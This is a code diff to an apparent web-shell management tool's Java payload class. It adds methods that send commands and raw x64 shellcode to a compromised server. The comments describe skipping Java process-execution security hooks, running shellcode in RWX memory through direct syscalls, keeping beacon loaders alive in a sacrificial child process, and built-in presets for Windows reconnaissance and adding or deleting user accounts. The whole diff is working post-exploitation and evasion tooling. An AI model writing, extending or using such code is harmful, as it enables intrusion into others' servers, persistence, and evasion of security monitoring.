@@ -465,6 +465,109 @@ public class JavaAShell extends AbstractPayload {
         return this.encoding.Decoding(result);
     }
 
+    /**
+     * JVM-level command execution: the target runs JvmExecModule which reaches the native
+     * create()/forkAndExec() through Unsafe.allocateInstance, skipping every Java-layer hook
+     * (Runtime.exec / ProcessBuilder.start / ProcessImpl.start / ProcessImpl ctor).
+     * mode: auto (default) | unsafe | reflect | pb
+     */
+    public String jvmExec(String commandStr) {
+        return jvmExec(commandStr, "auto");
+    }
+
+    public String jvmExec(String commandStr, String mode) {
+        ReqParameter parameter = new ReqParameter();
+        parameter.add("cmdLine", this.encoding.Encoding(commandStr));
+        parameter.add("mode", this.encoding.Encoding(mode == null ? "auto" : mode));
+        byte[] result = this.evalFunc((String)null, "jvmExec", parameter);
+        String decoded = this.encoding.Decoding(result);
+        return decoded;
+    }
+
+    /**
+     * JVM-level x64 shellcode executor: the target runs JvmShellcodeModule, which stages a direct-syscall trampoline in
+     * the JIT code cache (RWX), allocates an RWX page via NtAllocateVirtualMemory by syscall number (no kernel32/ntdll
+     * export call) and jumps to the shellcode inside java.exe. No DLL, JNA, JNI, thread or child process; JDK 6-17.
+     * shellcodeHex: x64 shellcode as a hex string ("48 c7 c0 37 13 00 00 c3", 0x / commas / newlines allowed);
+     * anything that is not valid hex is sent as UTF-8 bytes.
+     * Output ("回显"): the payload's stdout/stderr are captured (process std handles redirected to a DELETE_ON_CLOSE
+     * temp file while it runs) and returned under "----- stdout -----"; shellcode that writes into the buffer handed
+     * to it in rdx ({u64 cap; u64 len; u8 data[]}) gets it back under "----- out -----". The first line carries
+     * returned=<rax> and the byte counts.
+     * debug=true appends the step log (offsets, Method*, trampoline) for troubleshooting on the target.
+     */
+    public String jvmShellcode(String shellcodeHex) {
+        return jvmShellcode(shellcodeHex, false);
+    }
+
+    public String jvmShellcode(String shellcodeHex, boolean debug) {
+        return jvmShellcode(shellcodeHex, debug, true);
+    }
+
+    /** capture=false skips the stdout/stderr redirection (payload output then goes wherever the process sends it). */
+    public String jvmShellcode(String shellcodeHex, boolean debug, boolean capture) {
+        ReqParameter parameter = new ReqParameter();
+        parameter.add("shellcode", this.encoding.Encoding(shellcodeHex == null ? "" : shellcodeHex));
+        if (debug) {
+            parameter.add("debug", this.encoding.Encoding("1"));
+        }
+        if (!capture) {
+            parameter.add("capture", this.encoding.Encoding("0"));
+        }
+        byte[] result = this.evalFunc((String)null, "jvmShellcode", parameter);
+        return this.encoding.Decoding(result);
+    }
+
+    /** raw shellcode bytes (e.g. Donut output); the module reports whatever rax held when the shellcode returned. */
+    public String jvmShellcode(byte[] shellcode) {
+        ReqParameter parameter = new ReqParameter();
+        parameter.add("shellcode", shellcode);
+        byte[] result = this.evalFunc((String)null, "jvmShellcode", parameter);
+        return this.encoding.Decoding(result);
+    }
+
+    /**
+     * Isolation mode: the target spawns a sacrificial CHILD java.exe (same java.home), writes the bundled runner jar
+     * (childJar: assets/childrunner.jar from the calling plugin) to %TEMP%, feeds it the shellcode hex on stdin and
+     * collects its output. The child loads JvmShellcodeModule and executes the shellcode there, so ExitProcess /
+     * RtlExitUserProcess / a crashing payload kills only the child - the parent JVM and the web container survive.
+     * keep=true asks the runner to stay alive after the payload returns (keepalive), for payloads that start their own
+     * thread and return (e.g. a beacon loader).
+     */
+    public String jvmShellcodeChild(String shellcodeHex, byte[] childJar, boolean debug, boolean keep) {
+        ReqParameter parameter = new ReqParameter();
+        parameter.add("shellcode", this.encoding.Encoding(shellcodeHex == null ? "" : shellcodeHex));
+        parameter.add("childjar", childJar);
+        if (debug) {
+            parameter.add("debug", this.encoding.Encoding("1"));
+        }
+        if (keep) {
+            parameter.add("childkeep", this.encoding.Encoding("1"));
+        }
+        byte[] result = this.evalFunc((String)null, "jvmShellcode", parameter);
+        return this.encoding.Decoding(result);
+    }
+
+    /**
+     * In-process command execution WITHOUT a child process: the target runs one of JvmShellcodeModule's built-in
+     * shellcode presets inside java.exe and the output is captured from the process stdout.
+     * cmdLine: "whoami" | "dir [path]" | "type <file>" | "ps" | "env" | "users" | "useradd <name> <pass> [group]" |
+     *          "userdel <name>" | "ipconfig" | "netstat"
+     * (Windows recon via Win32 APIs: GetEnvironmentVariable / FindFirstFile / ReadFile / CreateToolhelp32Snapshot).
+     * For arbitrary programs use jvmExec (child process) or jvmShellcode (e.g. a Donut module).
+     */
+    public String jvmCmd(String cmdLine) {
+        String line = cmdLine == null ? "" : cmdLine.trim();
+        ReqParameter parameter = new ReqParameter();
+        int sp = line.indexOf(' ');
+        String cmd = sp < 0 ? line : line.substring(0, sp);
+        String arg = sp < 0 ? "" : line.substring(sp + 1).trim();
+        parameter.add("cmd", this.encoding.Encoding(cmd));
+        parameter.add("arg", this.encoding.Encoding(arg));
+        byte[] result = this.evalFunc((String)null, "jvmShellcode", parameter);
+        return this.encoding.Decoding(result);
+    }
+
     public String getOsInfo() {
         if (this.osInfo != null) {
             return this.osInfo;
@@ -695,6 +798,10 @@ public class JavaAShell extends AbstractPayload {
         // target fell through to payload.execSql(), whose DriverManager reflection
         // is blocked on JDK 16+. ExecSqlModule resolves drivers through public APIs.
         MODULE_CLASS_FILE_BY_METHOD.put("execSql", "ExecSqlModule.class");
+        // JVM-level exec: skips Runtime/ProcessBuilder/ProcessImpl.start/ctor hooks (2026-11-28)
+        MODULE_CLASS_FILE_BY_METHOD.put("jvmExec", "JvmExecModule.class");
+        // JVM-level x64 shellcode: direct-syscall RWX page inside java.exe, no DLL/JNA/JNI/child process (2026-11-28)
+        MODULE_CLASS_FILE_BY_METHOD.put("jvmShellcode", "JvmShellcodeModule.class");
         LinkedList<String> mysqlDrives = new LinkedList();
         LinkedList<String> oracleDrives = new LinkedList();
         LinkedList<String> sqlserverDrives = new LinkedList();
